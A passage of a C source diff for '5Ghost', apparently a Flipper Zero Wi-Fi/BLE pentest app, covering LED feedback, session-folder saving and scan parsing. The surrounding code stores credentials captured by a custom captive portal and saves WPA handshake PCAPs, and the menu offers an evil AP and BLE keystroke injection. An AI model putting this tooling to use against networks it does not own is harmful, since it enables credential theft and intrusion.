-// which is glaring in a dark room; a recon tool sweeping ~10s wants a calm pulse, not a strobe.
-// A custom dim-blue message (~12% brightness) is pulsed once per 500ms scan-loop tick and the
-// LED reset when the sweep ends. Scanning is a synchronous loop, so this needs no extra timer.
+// 5Ghost task8 / RGB-06: unified Flipper LED routing layer.
+// Low-brightness dim-blue scan pulse (~12% brightness) and LED-free error vibro fallback
+// so Stealth and BW16-Only modes never emit light from the Flipper RGB LED while keeping
+// tactile feedback intact.
 static const NotificationMessage msg_scan_blue_dim = {
     .type = NotificationMessageTypeLedBlue,
     .data.led.value = 0x20, // 32/255 ~12% — visible but not harsh; tune on hardware
@@ -819,6 +1133,48 @@ static const NotificationSequence seq_scan_pulse = {
     &message_blue_0,
     NULL,
 };
+static const NotificationSequence seq_error_vibro_only = {
+    &message_vibro_on,
+    &message_delay_50,
+    &message_vibro_off,
+    &message_delay_50,
+    &message_vibro_on,
+    &message_delay_50,
+    &message_vibro_off,
+    NULL,
+};
+
+static void ghost_flipper_led_reset(Ghost5App* app) {
+    if(app && app->notif) {
+        notification_message(app->notif, &sequence_reset_rgb);
+    }
+}
+
+static void ghost_flipper_led_scan_pulse(Ghost5App* app) {
+    if(app && app->notif && g5_rgb_flipper_led_allowed(&app->rgb_cfg)) {
+        notification_message(app->notif, &seq_scan_pulse);
+    }
+}
+
+static void ghost_flipper_led_result(Ghost5App* app, bool ok) {
+    NotificationApp* notif = (app && app->notif) ? app->notif :
+                                                   furi_record_open(RECORD_NOTIFICATION);
+    const bool opened_local = !(app && app->notif);
+    if(app && g5_rgb_flipper_led_allowed(&app->rgb_cfg)) {
+        notification_message(notif, ok ? &sequence_success : &sequence_error);
+    } else {
+        notification_message(notif, &sequence_reset_rgb);
+        notification_message(notif, ok ? &sequence_single_vibro : &seq_error_vibro_only);
+    }
+    if(opened_local) {
+        furi_record_close(RECORD_NOTIFICATION);
+    }
+}
+
+// 5Ghost P3 / RGB-06: non-intrusive SD-write / upload feedback routed through Flipper LED gate.
+static void ghost_notify_saved(Ghost5App* app, bool ok) {
+    ghost_flipper_led_result(app, ok);
+}
 
 // 5Ghost task10: send one PHTML* line and block until the module ACKs it (PHTMLOK, set on the
 // UART worker thread). ~1.5s budget per chunk — plenty for a 203-byte line at the module's slow
@@ -983,11 +1339,12 @@ static GhostPortalLoadResult ghost_load_custom_portal(Ghost5App* app) {
     ghost_portal_copy_basename(
         selected_basename, sizeof(selected_basename), furi_string_get_cstr(path));
 
-    // Read the file into a static buffer (the FAP stack is only 2KB — never put 4KB on it).
-    static uint8_t htmlbuf[CUSTOM_PORTAL_MAX];
+    // Read the file into a temporary heap buffer (off both the stack and permanent .bss).
+    uint8_t* htmlbuf = malloc(CUSTOM_PORTAL_MAX);
     size_t htmllen = 0;
-    File* file = storage_file_alloc(storage);
+    File* file = htmlbuf ? storage_file_alloc(storage) : NULL;
     const bool opened =
+        (file != NULL) &&
         storage_file_open(file, furi_string_get_cstr(path), FSAM_READ, FSOM_OPEN_EXISTING);
     bool read_ok = false;
     if(opened) {
@@ -998,12 +1355,13 @@ static GhostPortalLoadResult ghost_load_custom_portal(Ghost5App* app) {
         }
         storage_file_close(file);
     }
-    storage_file_free(file);
+    if(file) storage_file_free(file);
     furi_string_free(path);
     furi_record_close(RECORD_STORAGE);
     if(!read_ok) {
+        free(htmlbuf);
         ghost_portal_mark_failed(app);
-        ghost_notify_saved(false);
+        ghost_notify_saved(app, false);
         return GhostPortalLoadFailed;
     }
 
@@ -1032,6 +1390,7 @@ static GhostPortalLoadResult ghost_load_custom_portal(Ghost5App* app) {
             '\0'; // keep debug logging bounded; UART still sends the exact length
         ok = ghost_phtml_send_wait(app, line, 10 + n * 2 + 1);
     }
+    free(htmlbuf);
 
     if(ok) {
         app->captivePortal = CUSTOM_PORTAL_IDX;
@@ -1045,7 +1404,7 @@ static GhostPortalLoadResult ghost_load_custom_portal(Ghost5App* app) {
     } else {
         ghost_portal_mark_failed(app);
     }
-    ghost_notify_saved(ok);
+    ghost_notify_saved(app, ok);
     return ok ? GhostPortalLoadReady : GhostPortalLoadFailed;
 }
 
@@ -1066,55 +1425,186 @@ void custom_portal_file_scene_on_exit(void* context) {
     UNUSED(context);
 }
 
-static void ghost_export_scan_csv(Ghost5App* app) {
-    if(app->wifiCount <= 0) return;
-    Storage* storage = furi_record_open(RECORD_STORAGE);
-    ghost_ensure_data_dir(storage);
-    DateTime dt;
-    furi_hal_rtc_get_datetime(&dt);
-    char path[96];
-    snprintf(
-        path,
-        sizeof(path),
-        GHOST_DATA_DIR "/scans/scan_%04d%02d%02d_%02d%02d%02d.csv",
-        dt.year,
-        dt.month,
-        dt.day,
-        dt.hour,
-        dt.minute,
-        dt.second);
-    File* file = storage_file_alloc(storage);
-    if(storage_file_open(file, path, FSAM_WRITE, FSOM_CREATE_ALWAYS)) {
-        const char* hdr = "idx,ssid,bssid,channel,band,rssi,security,pmf\n";
-        storage_file_write(file, hdr, strlen(hdr));
+// One scan row must fit. A truncated row fails the save instead of writing past the buffer.
+#define GHOST_SCAN_CSV_ROW 192
+
+static char* ghost_scan_csv_alloc(const Ghost5App* app, size_t* out_len) {
+    const char* hdr = "idx,ssid,bssid,channel,band,rssi,security,pmf\n";
+    const size_t hdr_len = strlen(hdr);
+    if(!app || app->wifiCount < 0 || !out_len) return NULL;
+    const size_t cap = hdr_len + 1 + (size_t)app->wifiCount * GHOST_SCAN_CSV_ROW;
+    char* buf = malloc(cap);
+    if(!buf) return NULL;
+    memcpy(buf, hdr, hdr_len);
+    size_t used = hdr_len;
+    buf[used] = '\0';
+    for(int i = 0; i < app->wifiCount; i++) {
         char ssid_esc[80];
-        char row[200];
-        for(int i = 0; i < app->wifiCount; i++) {
-            csv_escape(app->wifiList[i].APssid, ssid_esc, sizeof(ssid_esc));
-            int n = snprintf(
-                row,
-                sizeof(row),
-                "%d,%s,%s,%d,%s,%d,%d,%d\n",
-                app->wifiList[i].idAP,
-                ssid_esc,
-                app->wifiList[i].APbssid,
-                app->wifiList[i].channel,
-                app->wifiList[i].channel > 14 ? "5G" : "2G",
-                app->wifiList[i].rssi,
-                app->wifiList[i].security,
-                ap_has_pmf(app->wifiList[i].security) ? 1 : 0);
-            if(n > 0) storage_file_write(file, row, (size_t)n);
+        char row[GHOST_SCAN_CSV_ROW];
+        const APDetails* ap = &app->wifiList[i];
+        csv_escape(ap->APssid ? ap->APssid : "", ssid_esc, sizeof(ssid_esc));
+        const int n = snprintf(
+            row,
+            sizeof(row),
+            "%d,%s,%s,%d,%s,%d,%d,%d\n",
+            ap->idAP,
+            ssid_esc,
+            ap->APbssid,
+            ap->channel,
+            ap->channel > 14 ? "5G" : "2G",
+            ap->rssi,
+            ap->security,
+            ap->pmf >= 0 ? ap->pmf : (ap_has_pmf(ap->security) ? 1 : 0));
+        if(n <= 0 || (size_t)n >= sizeof(row) || used + (size_t)n + 1 > cap) {
+            free(buf);
+            return NULL;
         }
-        app->scan_exported = true;
-        FURI_LOG_I(TAG, "5Ghost: scan exported -> %s", path);
-    } else {
-        FURI_LOG_E(TAG, "5Ghost: scan export failed: %s", storage_file_get_error_desc(file));
+        memcpy(buf + used, row, (size_t)n);
+        used += (size_t)n;
+        buf[used] = '\0';
     }
-    bool ok = app->scan_exported;
-    storage_file_close(file);
-    storage_file_free(file);
-    furi_record_close(RECORD_STORAGE);
-    ghost_notify_saved(ok); // P3: pulse after the record is closed (avoid nesting record opens)
+    *out_len = used;
+    return buf;
+}
+
+static void ghost_scan_session_rollback(
+    Storage* storage,
+    const char* dir,
+    const char* json_path,
+    const char* csv_path) {
+    if(json_path && json_path[0]) storage_simply_remove(storage, json_path);
+    if(csv_path && csv_path[0]) storage_simply_remove(storage, csv_path);
+    if(dir && dir[0]) storage_simply_remove(storage, dir);
+}
+
+static int ghost_scan_rounds(const Ghost5App* app);
+static bool ghost_evidence_atomic_write(
+    Storage* storage,
+    const char* final_path,
+    const uint8_t* data,
+    size_t length);
+
+static void g5_chf_deauth_summary(
+    const uint8_t* chs,
+    const uint16_t* deauths,
+    uint8_t n,
+    uint32_t* total_out,
+    uint8_t* ch_count_out,
+    uint8_t* peak_ch_out) {
+    if(total_out) *total_out = 0;
+    if(ch_count_out) *ch_count_out = 0;
+    if(peak_ch_out) *peak_ch_out = 0;
+    if(!chs || !deauths || n == 0) return;
+
+    uint32_t total = 0;
+    uint8_t ch_count = 0;
+    uint16_t best = 0;
+    uint8_t best_ch = 0;
+    for(uint8_t i = 0; i < n; i++) {
+        uint8_t ch = chs[i];
+        uint16_t d = deauths[i];
+        if(d == 0 || ch < 1 || ch > 196) continue;
+        total += (uint32_t)d;
+        ch_count++;
+        if(d > best || (d == best && ch < best_ch)) {
+            best = d;
+            best_ch = ch;
+        }
+    }
+    if(total_out) *total_out = total;
+    if(ch_count_out) *ch_count_out = ch_count;
+    if(peak_ch_out) *peak_ch_out = best_ch;
+}
+
+// SCAN:OK writes one directory. No AP has been chosen, so the target is the
+// empty address on channel 0 and tx_attempted stays false. The CSV holds the
+// rows. A failed commit removes the new directory and the list says Save failed.
+static void ghost_save_scan_session(Ghost5App* app) {
+    char* csv = NULL;
+    char* json = NULL;
+    size_t csv_len = 0;
+    size_t json_len = 0;
+    bool ok = false;
+    bool storage_open = false;
+    char id[G5_SESSION_ID_MAX];
+    char dir[80];
+    char json_path[96];
+    char csv_path[96];
+    id[0] = '\0';
+    dir[0] = '\0';
+    json_path[0] = '\0';
+    csv_path[0] = '\0';
+
+    csv = ghost_scan_csv_alloc(app, &csv_len);
+    json = malloc(512);
+    if(csv && json && csv_len > 0) {
+        uint32_t heard_frames = 0;
+        uint8_t heard_chs = 0;
+        uint8_t heard_peak = 0;
+        g5_chf_deauth_summary(
+            app->chf_ch, app->chf_deauth, app->chf_n, &heard_frames, &heard_chs, &heard_peak);
+        const G5SessionJsonIn in = {
+            .region = app->region,
+            .antenna = G5SessionAntennaUnknown,
+            .rounds = ghost_scan_rounds(app),
+            .bssid = "00:00:00:00:00:00",
+            .channel = 0,
+            .tx_attempted = false,
+            .heard_deauth_frames = heard_frames,
+            .heard_deauth_channels = heard_chs,
+            .heard_deauth_peak_channel = heard_peak,
+        };
+        json_len = g5_session_build_json(&in, json, 512);
+    }
+    if(csv && json && json_len > 0) {
+        Storage* storage = furi_record_open(RECORD_STORAGE);
+        storage_open = true;
+        ghost_ensure_data_dir(storage);
+        DateTime dt;
+        furi_hal_rtc_get_datetime(&dt);
+        if(g5_session_format_id(
+               id,
+               sizeof(id),
+               (unsigned)dt.year,
+               (unsigned)dt.month,
+               (unsigned)dt.day,
+               (unsigned)dt.hour,
+               (unsigned)dt.minute,
+               (unsigned)dt.second,
+               (uint32_t)furi_get_tick()) > 0) {
+            const int nd = snprintf(dir, sizeof(dir), GHOST_DATA_DIR "/%s", id);
+            const int nj = snprintf(json_path, sizeof(json_path), "%s/session.json", dir);
+            const int nc = snprintf(csv_path, sizeof(csv_path), "%s/scan.csv", dir);
+            if(nd > 0 && (size_t)nd < sizeof(dir) && nj > 0 && (size_t)nj < sizeof(json_path) &&
+               nc > 0 && (size_t)nc < sizeof(csv_path) && storage_simply_mkdir(storage, dir)) {
+                const bool json_ok = ghost_evidence_atomic_write(
+                    storage, json_path, (const uint8_t*)json, json_len);
+                const bool csv_ok =
+                    json_ok &&
+                    ghost_evidence_atomic_write(storage, csv_path, (const uint8_t*)csv, csv_len);
+                if(json_ok && csv_ok) {
+                    ok = true;
+                } else {
+                    ghost_scan_session_rollback(storage, dir, json_path, csv_path);
+                }
+            }
+        }
+    }
+    free(csv);
+    free(json);
+    if(storage_open) furi_record_close(RECORD_STORAGE);
+    if(ok) {
+        const size_t n = strlen(id);
+        memcpy(app->scan_session_id, id, n + 1);
+        app->scan_exported = true;
+        app->scan_save_failed = false;
+        FURI_LOG_I(TAG, "5Ghost: scan session -> %s", dir);
+    } else {
+        app->scan_exported = false;
+        app->scan_save_failed = true;
+        FURI_LOG_E(TAG, "5Ghost: scan session save failed");
+    }
+    ghost_notify_saved(app, ok);
 }
 
 // Append one captured credential line to the per-session creds file (lazily named).
@@ -1147,7 +1637,7 @@ static void ghost_save_cred(Ghost5App* app, const char* cred) {
     storage_file_close(file);
     storage_file_free(file);
     furi_record_close(RECORD_STORAGE);
-    ghost_notify_saved(ok); // P3: confirm each captured credential hit the card
+    ghost_notify_saved(app, ok); // P3: confirm each captured credential hit the card
 }
 
 // ---- 5Ghost P2: handshake capture -> PCAP on SD -----------------------------
@@ -1331,103 +1821,24 @@ static bool ghost_resolve_session_id(Ghost5App* app, char* out, size_t cap) {
                (uint32_t)furi_get_tick()) > 0;
 }
 
-static bool
-    ghost_session_path(char* out, size_t cap, G5AuditFileKind kind, const char* session_id) {
-    char base[G5_AUDIT_BASENAME_MAX];
-    if(g5_audit_basename(kind, session_id, base, sizeof(base)) == 0) return false;
-    return g5_audit_join_path(GHOST_DATA_DIR, base, out, cap) > 0;
-}
-
-// ghost_evidence_atomic_write appends ".tmp" into a 112-byte stack buffer.
-static bool ghost_path_fits_evidence(const char* path) {
-    return path && path[0] && strlen(path) + 4 < 112;
-}
-
-static G5AuditFileKind ghost_capture_sibling(G5AuditFileKind kind) {
-    switch(kind) {
-    case G5AuditFileCapturePcap:
-        return G5AuditFileCaptureJson;
-    case G5AuditFileCaptureJson:
-        return G5AuditFileCapturePcap;
-    case G5AuditFilePmkid22000:
-        return G5AuditFilePmkidJson;
-    case G5AuditFilePmkidJson:
-        return G5AuditFilePmkid22000;
-    case G5AuditFileAuditJson:
-        return kind;
-    }
-    return kind;
-}
-
-// Flat GHOST_DATA_DIR file from 2.8.0 and earlier. A sibling counts: the pcap and
-// its JSON stay in the same layout.
-static bool
-    ghost_legacy_capture_exists(Storage* storage, G5AuditFileKind kind, const char* session_id) {
-    char path[112];
-    if(!storage) return false;
-    if(ghost_session_path(path, sizeof(path), kind, session_id) &&
-       storage_file_exists(storage, path))
-        return true;
-    const G5AuditFileKind sibling = ghost_capture_sibling(kind);
-    if(sibling == kind) return false;
-    if(!ghost_session_path(path, sizeof(path), sibling, session_id)) return false;
-    return storage_file_exists(storage, path);
-}
-
-static bool ghost_typed_capture_path(
+// File name keeps the capture/audit id. The directory is the scan session.
+// No scan session means no pass path, so the caller must not say Complete.
+static bool ghost_session_path(
+    const Ghost5App* app,
     char* out,
     size_t cap,
     G5AuditFileKind kind,
-    const char* session_id,
-    const char* ssid) {
-    const char* sub = g5_audit_kind_subdir(kind);
-    if(!sub) return false;
-    char base[G5_AUDIT_BASENAME_MAX];
-    if(g5_audit_capture_basename(kind, session_id, ssid, base, sizeof(base)) == 0) return false;
-    char dir[64];
-    const int n = snprintf(dir, sizeof(dir), "%s/%s", GHOST_DATA_DIR, sub);
-    if(n <= 0 || (size_t)n >= sizeof(dir)) return false;
-    if(g5_audit_join_path(dir, base, out, cap) == 0) return false;
-    if(!ghost_path_fits_evidence(out)) {
-        out[0] = '\0';
-        return false;
-    }
-    return true;
+    const char* file_session_id) {
+    if(!app) return false;
+    return g5_audit_capture_path(
+               GHOST_DATA_DIR, app->scan_session_id, kind, file_session_id, out, cap) > 0;
 }
 
-// New captures go to a type subfolder and, when the SSID sanitizes, include that
-// slug next to the session id. An existing flat file for this session is reused
-// so a card written by an older build is not split across two layouts.
-static bool ghost_capture_dest(
-    Storage* storage,
-    char* out,
-    size_t cap,
-    G5AuditFileKind kind,
-    const char* session_id,
-    const char* ssid) {
-    if(ghost_legacy_capture_exists(storage, kind, session_id) &&
-       ghost_session_path(out, cap, kind, session_id) && ghost_path_fits_evidence(out))
-        return true;
-    if(ghost_typed_capture_path(out, cap, kind, session_id, ssid)) return true;
-    if(!ghost_session_path(out, cap, kind, session_id) || !ghost_path_fits_evidence(out)) {
-        if(out && cap) out[0] = '\0';
-        return false;
-    }
-    return true;
-}
-
-static const char* ghost_path_basename(const char* path) {
-    const char* slash = path ? strrchr(path, '/') : NULL;
-    return (slash && slash[1]) ? slash + 1 : path;
-}
-
-static bool ghost_store_basename(char* out, size_t cap, const char* path) {
-    const char* base = ghost_path_basename(path);
-    if(!out || cap == 0 || !base || !base[0]) return false;
-    const size_t n = strlen(base);
-    if(n + 1 > cap) return false;
-    memcpy(out, base, n + 1);
-    return true;
+static void ghost_mkdir_scan_session(Ghost5App* app, Storage* storage) {
+    char dir[80];
+    if(!app || !storage) return;
+    if(g5_audit_join_path(GHOST_DATA_DIR, app->scan_session_id, dir, sizeof(dir)) == 0) return;
+    storage_simply_mkdir(storage, dir);
 }
 
 // Finalize a capture on the main thread. A valid result is a two-file evidence
@@ -1442,37 +1853,33 @@ static bool ghost_hs_flush(Ghost5App* app) {
     Storage* storage = furi_record_open(RECORD_STORAGE);
     ghost_ensure_data_dir(storage);
     char session_id[G5_SESSION_ID_MAX];
-    char pcap_path[112];
-    char json_path[112];
+    char pcap_path[160];
+    char json_path[160];
     if(!ghost_resolve_session_id(app, session_id, sizeof(session_id)) ||
-       !ghost_capture_dest(
-           storage, pcap_path, sizeof(pcap_path), G5AuditFileCapturePcap, session_id, app->hs_ssid) ||
-       !ghost_capture_dest(
-           storage,
-           json_path,
-           sizeof(json_path),
-           G5AuditFileCaptureJson,
-           session_id,
-           app->hs_ssid)) {
+       !ghost_session_path(app, pcap_path, sizeof(pcap_path), G5AuditFileCapturePcap, session_id) ||
+       !ghost_session_path(app, json_path, sizeof(json_path), G5AuditFileCaptureJson, session_id)) {
         furi_record_close(RECORD_STORAGE);
         return false;
     }
+    ghost_mkdir_scan_session(app, storage);
 
     bool pcap_ok = false;
     if(quality_valid && app->hs_buf && app->hs_buf_len > 24) {
         pcap_ok = ghost_evidence_atomic_write(storage, pcap_path, app->hs_buf, app->hs_buf_len);
     }
 
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
     char escaped_ssid[96];
     char escaped_fw[48];
     char escaped_caps[32];
     size_t escaped_length;
-    const bool escaped =
-        g5_evidence_json_escape(
-            app->hs_ssid, escaped_ssid, sizeof(escaped_ssid), &escaped_length) &&
-        g5_evidence_json_escape(
-            app->fw_version, escaped_fw, sizeof(escaped_fw), &escaped_length) &&
-        g5_evidence_json_escape(app->fw_caps, escaped_caps, sizeof(escaped_caps), &escaped_length);
+    const bool escaped = g5_evidence_json_escape(
+                             app->hs_ssid, escaped_ssid, sizeof(escaped_ssid), &escaped_length) &&
+                         g5_evidence_json_escape(
+                             ident.fw_version, escaped_fw, sizeof(escaped_fw), &escaped_length) &&
+                         g5_evidence_json_escape(
+                             ident.fw_caps, escaped_caps, sizeof(escaped_caps), &escaped_length);
 
     bool json_ok = false;
     char* json = escaped ? malloc(1024) : NULL;
@@ -1555,9 +1962,9 @@ static bool ghost_hs_flush(Ghost5App* app) {
     }
     app->hs_buf_len = 0;
     if(ok)
-        ghost_notify_saved(true);
+        ghost_notify_saved(app, true);
     else if(quality_valid || !json_ok)
-        ghost_notify_saved(false);
+        ghost_notify_saved(app, false);
     return ok;
 }
 
@@ -1600,8 +2007,9 @@ static const HomeItem home_items[] = {
     {"BLE", BleScan, 'L'}, // detector + saved-advert replay; hidden unless caps 'L'
     {"iBeacon Spoof", IBeaconSpoof, 'I'}, // ⑦b: broadcast a custom iBeacon; hidden unless caps 'I'
     {"BadBLE HID", BadBleHid, 'K'}, // ⑧b: BLE HID keystroke injection; hidden unless caps 'K'
-    {"Send Beacon", CustomBeacon, 0},
+    {"Send Beacon", CustomBeacon, 'B'},
     {"Create AP", CreateAP, 'E'}, // P4 BP-7: evil/AP needs E cap (P3); hidden under DSB fw
+    {"Settings", SettingsMenu, 0},
     {"About 5Ghost", Help, 0},
     // no "Exit" item — Back from the home menu exits (Flipper convention); STOP is sent
     // to the module on exit in ghost5_app().
@@ -1678,10 +2086,10 @@ static void ghost_home_draw_callback(Canvas* canvas, void* model) {
     canvas_set_color(canvas, ColorBlack);
 
     // header: the same component as every other screen — brand + firmware status word
-    const char* st = (app->fw_status == FwOfficial) ?
-                         (fw_update_available(app) ? "Official !" : "Official") :
-                     (app->fw_status == FwUnofficial) ? "Unofficial" :
-                                                        "No module";
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    const char* st = g5_ident_home_status(
+        ident.status, fw_update_available_ver(ident.status, ident.fw_version));
     ghost_ui_header(canvas, "5Ghost", st);
     // (task7 brand ghost mark removed: at 128x64 an 11px icon beside the bold FontPrimary title
     // read oversized and misaligned on device. The ghost_hdr.png asset is kept for the splash,
@@ -1756,6 +2164,10 @@ static bool ghost_home_input_callback(InputEvent* event, void* context) {
         case BadBleHid:
             scene_manager_next_scene(app->scene_manager, badbleConfigScene);
             break;
+        case SettingsMenu:
+            scene_manager_set_scene_state(app->scene_manager, settingsMenuScene, 0);
+            scene_manager_next_scene(app->scene_manager, settingsMenuScene);
+            break;
         case Help:
             scene_manager_next_scene(app->scene_manager, helpScene);
             break;
@@ -1794,9 +2206,11 @@ static void app_free(Ghost5App* app);
 void splash_scene_on_enter(void* context) {
     Ghost5App* app = context;
     app->splash_ticks = 0;
-    app->fw_status = FwNoModule;
-    app->fw_version[0] = '\0';
-    app->fw_caps[0] = '\0';
+    G5IdentInfo empty_ident;
+    memset(&empty_ident, 0, sizeof(empty_ident));
+    empty_ident.status = G5_FW_NO_MODULE;
+    fw_ident_store(app, &empty_ident);
+    app->rgb_sent = false;
     with_view_model(
         app->splash_view,
         SplashModel * m,
@@ -1816,12 +2230,16 @@ bool splash_scene_on_event(void* context, SceneManagerEvent event) {
         return false;
 
     app->splash_ticks++;
-    if((app->splash_ticks % 4) == 0 && app->fw_status == FwNoModule && app->uart_helper) {
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if((app->splash_ticks % 4) == 0 && ident.status == G5_FW_NO_MODULE && app->uart_helper) {
         uart_helper_send(app->uart_helper, "HELLO\n", 6);
     }
     with_view_model(app->splash_view, SplashModel * m, { m->ticks = app->splash_ticks; }, true);
-    if((app->fw_status != FwNoModule && app->splash_ticks >= GHOST_SPLASH_TICKS_MIN) ||
+    if((ident.status != G5_FW_NO_MODULE && app->splash_ticks >= GHOST_SPLASH_TICKS_MIN) ||
        app->splash_ticks >= GHOST_SPLASH_TICKS_MAX) {
+        ghost_region_send_if_connected(app);
+        ghost_rgb_send_if_connected(app);
         scene_manager_next_scene(app->scene_manager, mainMenuScene);
     }
     return true;
@@ -1833,7 +2251,6 @@ void splash_scene_on_exit(void* context) {
 }
 
 void main_menu_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     with_view_model(
         app->home_view,
@@ -1847,7 +2264,9 @@ void main_menu_scene_on_enter(void* context) {
         },
         true);
     view_dispatcher_switch_to_view(app->view_dispatcher, mainMenuView);
-    if(app->fw_status == FwNoModule && app->uart_helper) {
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status == G5_FW_NO_MODULE && app->uart_helper) {
         app->splash_ticks = 0;
         uart_helper_send(app->uart_helper, "HELLO\n", 6);
         furi_timer_start(app->splash_timer, furi_ms_to_ticks(100));
@@ -1858,8 +2277,12 @@ bool main_menu_scene_on_event(void* context, SceneManagerEvent event) {
     if(event.type != SceneManagerEventTypeCustom || event.event != GHOST_EVT_SPLASH_TICK) {
         return false; // home navigation is handled in the view input callback
     }
-    if(app->fw_status != FwNoModule) {
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status != G5_FW_NO_MODULE) {
         furi_timer_stop(app->splash_timer);
+        ghost_region_send_if_connected(app);
+        ghost_rgb_send_if_connected(app);
         with_view_model(app->home_view, HomeModel * m, { UNUSED(m); }, true);
         return true;
     }
@@ -1872,22 +2295,334 @@ bool main_menu_scene_on_event(void* context, SceneManagerEvent event) {
 }
 
 void main_menu_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     furi_timer_stop(app->splash_timer);
 }
 // A new LISTAP frees the table, so the hub must not offer "AP list" until SCAN:OK.
 static void ghost_wifi_sweep_begin(Ghost5App* app) {
     app->wifi_sweep_done = false;
+    app->scan_save_failed = false;
 }
 
 static void ghost_wifi_sweep_finish(Ghost5App* app) {
     app->wifi_sweep_done = (scanFinish == true);
 }
 
-void scan_networks_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
+// P2-03. Default stays the no-argument LISTAP. Three rounds is the only other command.
+static int ghost_scan_rounds(const Ghost5App* app) {
+    return (app->scan_rounds == 3) ? 3 : 1;
+}
 
+static int ghost_listap_wait_ticks(const Ghost5App* app) {
+    const int rounds = ghost_scan_rounds(app);
+    return AUDIT_LISTAP_TICKS * rounds;
+}
+
+static void ghost_send_listap(Ghost5App* app) {
+    if(ghost_scan_rounds(app) == 3) {
+        uart_helper_send(app->uart_helper, "LISTAP 3\n", 9);
+    } else {
+        uart_helper_send(app->uart_helper, "LISTAP\n", 7);
+    }
+}
+
+// CHF:<ch>|b=<n>|p=<n>|d=<n>|x=<n>. Returns false on any other shape.
+// Each count stops at 255, matching the firmware uint8 buckets.
+static bool ghost_chf_parse(const char* s, int* ch_out, int* frames_out, int* deauth_out) {
+    const char* p;
+    int ch = 0;
+    int b, pr, d, x;
+
+    if(!s || strncmp(s, "CHF:", 4) != 0) return false;
+    p = s + 4;
+    if(*p < '0' || *p > '9') return false;
+    while(*p >= '0' && *p <= '9') {
+        ch = ch * 10 + (*p - '0');
+        if(ch > 196) return false;
+        p++;
+    }
+    if(ch < 1 || *p != '|') return false;
+
+    b = pr = d = x = -1;
+    while(*p == '|') {
+        int* slot = NULL;
+        int v = 0;
+        p++;
+        if(p[0] == 'b' && p[1] == '=')
+            slot = &b;
+        else if(p[0] == 'p' && p[1] == '=')
+            slot = &pr;
+        else if(p[0] == 'd' && p[1] == '=')
+            slot = &d;
+        else if(p[0] == 'x' && p[1] == '=')
+            slot = &x;
+        else
+            return false;
+        p += 2;
+        if(*p < '0' || *p > '9') return false;
+        while(*p >= '0' && *p <= '9') {
+            v = v * 10 + (*p - '0');
+            if(v > 255) v = 255;
+            p++;
+        }
+        *slot = v;
+    }
+    if(*p == '\r') p++;
+    if(*p != '\0') return false;
+    if(b < 0 || pr < 0 || d < 0 || x < 0) return false;
+    if(ch_out) *ch_out = ch;
+    if(frames_out) *frames_out = b + pr + d + x;
+    if(deauth_out) *deauth_out = x;
+    return true;
+}
+
+static void ghost_chf_reset(Ghost5App* app) {
+    app->chf_seen = false;
+    app->chf_n = 0;
+    memset(app->chf_deauth, 0, sizeof(app->chf_deauth));
+}
+
+// A zero line still marks the sweep as having CHF rows. Positive counts sum
+// when the same channel is printed again (one line per sweep, up to 3 sweeps).
+static void ghost_chf_add(Ghost5App* app, int ch, int frames, int deauth_x) {
+    uint32_t sum;
+    uint32_t dsum;
+
+    if(ch < 1 || ch > 196 || frames < 0) return;
+    if(deauth_x < 0) deauth_x = 0;
+    if(deauth_x > 255) deauth_x = 255;
+    app->chf_seen = true;
+    if(frames == 0) return;
+    for(uint8_t i = 0; i < app->chf_n; i++) {
+        if(app->chf_ch[i] != (uint8_t)ch) continue;
+        sum = (uint32_t)app->chf_frames[i] + (uint32_t)frames;
+        if(sum > 65535u) sum = 65535u;
+        app->chf_frames[i] = (uint16_t)sum;
+        dsum = (uint32_t)app->chf_deauth[i] + (uint32_t)deauth_x;
+        if(dsum > 65535u) dsum = 65535u;
+        app->chf_deauth[i] = (uint16_t)dsum;
+        return;
+    }
+    if(app->chf_n >= (uint8_t)(sizeof(app->chf_ch) / sizeof(app->chf_ch[0]))) return;
+    app->chf_ch[app->chf_n] = (uint8_t)ch;
+    app->chf_frames[app->chf_n] = (uint16_t)frames;
+    app->chf_deauth[app->chf_n] = (uint16_t)deauth_x;
+    app->chf_n++;
+}
+
+// Bars use frames only when some channel heard at least one counted frame.
+// All-zero CHF rows carry no bar height, so the map stays on AP counts.
+static bool ghost_chf_use_frames(const Ghost5App* app) {
+    if(!app->chf_seen) return false;
+    for(uint8_t i = 0; i < app->chf_n; i++) {
+        if(app->chf_frames[i] > 0) return true;
+    }
+    return false;
+}
+
+static void ghost_listap_begin(Ghost5App* app) {
+    FuriString* to_free = NULL;
+    if(app->ap_lines_mutex &&
+       furi_mutex_acquire(app->ap_lines_mutex, FuriWaitForever) == FuriStatusOk) {
+        if(ghost_scan_rounds(app) == 3) {
+            if(!app->ap_lines) app->ap_lines = furi_string_alloc();
+            if(app->ap_lines) furi_string_reset(app->ap_lines);
+            app->listap_defer = (app->ap_lines != NULL);
+        } else {
+            app->listap_defer = false;
+            to_free = app->ap_lines;
+            app->ap_lines = NULL;
+        }
+        furi_mutex_release(app->ap_lines_mutex);
+    } else {
+        app->listap_defer = false;
+    }
+    if(to_free) furi_string_free(to_free);
+    ghost_chf_reset(app);
+    ghost_send_listap(app);
+}
+
+static void ghost_listap_note(Ghost5App* app, const char* line) {
+    if(!app->listap_defer || !line || !app->ap_lines_mutex) return;
+    if(furi_mutex_acquire(app->ap_lines_mutex, FuriWaitForever) == FuriStatusOk) {
+        if(app->listap_defer && app->ap_lines && furi_string_size(app->ap_lines) <= 48000) {
+            furi_string_cat_str(app->ap_lines, line);
+            furi_string_cat_str(app->ap_lines, "\n");
+        }
+        furi_mutex_release(app->ap_lines_mutex);
+    }
+}
+
+static APDetails* ghost_find_bssid(Ghost5App* app, const char* bssid) {
+    if(!bssid || !bssid[0]) return NULL;
+    for(int i = 0; i < app->wifiCount; i++) {
+        if(strcmp(app->wifiList[i].APbssid, bssid) == 0) return &app->wifiList[i];
+    }
+    return NULL;
+}
+
+// Field 2 of "AP:idx|ssid|bssid|...". Empty SSID stays empty, so the BSSID does not shift.
+static void ghost_bssid_from_ap_line(const char* line, size_t len, char* out) {
